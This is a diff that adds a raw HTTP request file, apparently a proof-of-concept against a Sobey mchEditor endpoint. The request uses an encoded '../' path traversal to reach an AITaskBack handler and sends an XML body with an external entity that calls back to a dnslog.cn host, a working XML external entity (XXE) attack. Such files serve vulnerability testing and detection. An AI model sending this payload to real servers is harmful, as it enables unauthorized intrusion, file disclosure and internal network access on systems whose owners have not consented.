@@ -1,0 +1,11 @@
+POST /sobey-mchEditor/js/%2e%2e/mch/AIInt/AITaskBack?contentid=1&token=&siteCode= HTTP/1.1
+Host: 
+Content-Type: application/xml
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "http://xxe.2qa24o.dnslog.cn/xxe_test">
+]>
+<root>
+  <TextResult>&xxe;</TextResult>
+</root>
